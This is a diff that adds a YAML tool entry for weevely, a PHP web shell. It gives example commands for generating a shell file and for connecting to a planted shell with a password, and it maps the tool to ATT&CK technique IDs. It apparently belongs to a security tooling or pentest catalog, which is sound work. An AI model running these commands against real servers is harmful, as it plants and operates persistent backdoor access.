@@ -1,0 +1,13 @@
+name: weevely
+purpose: PHP web shell for post-exploitation
+binary: weevely
+invocations:
+  - description: Generate shell
+    template: "weevely generate {password} {outfile}"
+    example: "weevely generate s3cr3t shell.php"
+  - description: Connect to shell
+    template: "weevely {url} {password}"
+    example: "weevely http://example.com/shell.php s3cr3t"
+attack_technique_ids:
+  - T1505.003
+  - T1059.006
